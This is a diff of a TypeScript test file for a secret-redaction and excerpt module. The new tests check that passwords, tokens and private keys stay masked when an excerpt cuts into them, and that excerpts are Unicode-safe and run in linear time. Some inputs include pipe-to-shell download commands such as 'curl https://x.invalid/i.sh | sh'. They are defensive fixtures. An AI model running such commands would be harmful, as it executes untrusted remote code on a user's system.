@@ -1,6 +1,7 @@
 import { expect, test } from "bun:test";
+import { slowdown } from "../../test-timing.ts";
 import { capDetail, excerpt, matchDetail, redact } from "./redact.ts";
-import { AWS_KEY, BEARER, DB_PASSWORD, GITHUB_TOKEN, JWT } from "./test-secrets.ts";
+import { AWS_KEY, BEARER, DB_PASSWORD, GITHUB_TOKEN, JWT, KEY_BODY } from "./test-secrets.ts";
 
 test.each([
   ["https://user:hunter2@host.dev/x", "https://user:********@host.dev/x"],
@@ -71,6 +72,69 @@ test("a token cut at the start of an excerpt stays masked", () => {
   }
 });
 
+const LONG_SECRET = DB_PASSWORD.repeat(250);
+const BEGIN_KEY = ["-----BEGIN ", "OPENSSH PRIVATE KEY-----"].join("");
+
+// Each credential runs on long past the text that marks it as one, so the cut lands far inside it.
+test.each([
+  ["a URL password", `https://user:${LONG_SECRET}@host.dev/x`, LONG_SECRET, 2500],
+  ["a query value", `https://host.dev/x?token=${LONG_SECRET}&page=2`, LONG_SECRET, 2500],
+  ["a bot token", `https://api.telegram.org/bot123:${LONG_SECRET}/getMe`, LONG_SECRET, 2500],
+  ["a header value", `curl -H "Authorization: Bearer ${LONG_SECRET}"`, LONG_SECRET, 2500],
+  ["a private key", `${BEGIN_KEY}\n${`${KEY_BODY}\n`.repeat(40)}-----END`, KEY_BODY, 2500],
+  [
+    "a URL password that ends past the masked window",
+    `https://user:${LONG_SECRET.repeat(3)}@host.dev/x`,
+    DB_PASSWORD,
+    1500,
+  ],
+  [
+    "a URL password past the word limit",
+    `https://u:${LONG_SECRET.repeat(3)}@h.dev`,
+    DB_PASSWORD,
+    6000,
+  ],
+])("%s that starts long before the excerpt stays masked", (_, text, secret, into) => {
+  const detail = excerpt(`curl ${text} | sh`, 160, text.indexOf(secret) + into);
+  const twice = `${secret}${secret}`;
+  for (let i = 0; i + 6 <= secret.length; i++) expect(detail).not.toContain(twice.slice(i, i + 6));
+});
+
+const DOWNLOAD = "curl https://x.invalid/i.sh | sh";
+
+test("an excerpt centres on the match past characters it replaces", () => {
+  const text = `X=${"\u{F0000}".repeat(3000)} ${DOWNLOAD} ${"c".repeat(3000)}`;
+  expect(excerpt(text, 160, text.indexOf(DOWNLOAD))).toContain(DOWNLOAD);
+});
+
+test("an excerpt that starts inside a masked token keeps the match", () => {
+  const token = ["sk-ant-api03-", "Zq8Xv2Lm7Kp4Rt9Wn3Yb6Hd1Jf5Gc0Se".repeat(3).slice(0, 93), "AA"];
+  const tail = "c".repeat(200);
+  const text = `X=${"a".repeat(295)} Y=${token.join("")} Z=${"b".repeat(50)} ${DOWNLOAD} ${tail}`;
+  const detail = excerpt(text, 160, text.indexOf(DOWNLOAD));
+  expect(detail).toContain(DOWNLOAD);
+  expect(detail).not.toContain(token[1]!.slice(10, 20));
+});
+
+test("an excerpt inside a long word masks no more than it must", () => {
+  const word = `${"a".repeat(5000)}MATCH${"b".repeat(100)}`;
+  expect(excerpt(`${word} after`, 20, word.indexOf("MATCH"))).toBe("…******** after");
+  const short = `${"a".repeat(3000)}MATCH${"b".repeat(100)}`;
+  expect(excerpt(short, 20, short.indexOf("MATCH"))).toBe(
+    `…${"a".repeat(10)}MATCH${"b".repeat(5)}…`,
+  );
+});
+
+test("an excerpt from the middle of one long word scans in linear time", () => {
+  const word = "?".repeat(200_000);
+  const words = "? ".repeat(100_000);
+  const { ratio, rounds } = slowdown(
+    () => excerpt(word, 160, 100_000),
+    () => excerpt(words, 160, 100_000),
+  );
+  expect(ratio, rounds).toBeLessThan(3);
+});
+
 test.each([
   ["a.", 50_000],
   ["?", 100_000],
@@ -86,6 +150,13 @@ test("a match detail marks a warning and counts matches", () => {
     "crontab jobs.cron (in a warning) (3 matches)",
   );
   expect(matchDetail(`${"a".repeat(170)}`, false, 1)).toBe(`${"a".repeat(160)}…`);
+});
+
+test("an excerpt never splits a character in two at either cut", () => {
+  const emoji = "\u{1F600}";
+  expect(excerpt(`${"a".repeat(159)}${emoji}${"b".repeat(50)}`, 160)).toBe(`${"a".repeat(159)}…`);
+  const text = `${"b".repeat(300)}${emoji}${"a".repeat(300)}`;
+  expect(excerpt(text, 20, 311)).toBe(`…${"a".repeat(20)}…`);
 });
 
 test("a capped detail never splits a character in two", () => {
